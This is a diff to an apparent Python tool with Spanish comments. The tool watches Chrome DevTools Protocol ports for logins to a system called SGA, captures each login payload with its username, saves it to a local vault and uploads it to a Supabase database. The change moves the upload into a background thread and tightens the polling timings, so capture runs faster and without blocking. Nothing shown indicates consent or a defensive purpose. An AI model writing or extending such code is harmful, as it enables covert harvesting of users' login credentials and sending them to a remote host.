@@ -791,6 +791,24 @@ def _listening_ports(puertos: list[int]) -> list[int]:
     return [p for p, ok in zip(puertos, resultados) if ok]
 
 
+def _upload_supabase_async(payload: dict[str, str]) -> None:
+    """Sube la captura a Supabase en segundo plano para no bloquear el sondeo CDP."""
+    import threading
+
+    def _run() -> None:
+        try:
+            supabase_bridge.insert_row(payload)
+            _log_cdp(f"insertado ok user={payload.get('username', '')}")
+        except Exception as exc:
+            _log_cdp(f"supabase err={exc}")
+            try:
+                vault.enqueue_pending(payload)
+            except Exception:
+                pass
+
+    threading.Thread(target=_run, daemon=True).start()
+
+
 def _do_watch_cdp(args: argparse.Namespace) -> int:
     """Escucha logins del SGA por CDP de forma continua sin duplicar lecturas."""
     import time
@@ -837,13 +855,13 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
         if not hay_login_abierto:
             ultimo_capturado = None
         if not candidatos:
-            time.sleep(args.poll)
+            time.sleep(min(float(args.poll), 0.1))
             continue
         _log_cdp(f"vigilando puertos={candidatos} urls={urls_detectadas}")
         try:
             payload = core.wait_for_login(
-                candidatos, timeout=300.0, poll=0.05, settle=0.15, grace_polls=1,
-                idle_timeout=3.0,
+                candidatos, timeout=300.0, poll=0.04, settle=0.45, grace_polls=1,
+                idle_timeout=2.5,
             )
         except Exception as exc:
             _log_cdp(f"wait_for_login puertos={candidatos} err={exc}")
@@ -854,23 +872,14 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
         )
         if firma == ultimo_capturado or vault.es_duplicado_reciente(payload, ventana_segundos=30.0):
             _log_cdp(f"duplicado omitido user={firma[0]}")
-            time.sleep(0.2)
+            time.sleep(0.05)
             continue
         ultimo_capturado = firma
         try:
             vault.append(payload)
         except Exception as exc:
             _log_cdp(f"vault err={exc}")
-        try:
-            supabase_bridge.insert_row(payload)
-            _log_cdp(f"insertado ok user={firma[0]}")
-        except Exception as exc:
-            _log_cdp(f"supabase err={exc}")
-            try:
-                vault.enqueue_pending(payload)
-            except Exception:
-                pass
-        time.sleep(0.15)
+        _upload_supabase_async(payload)
 
 
 def main(argv: list[str] | None = None) -> int:
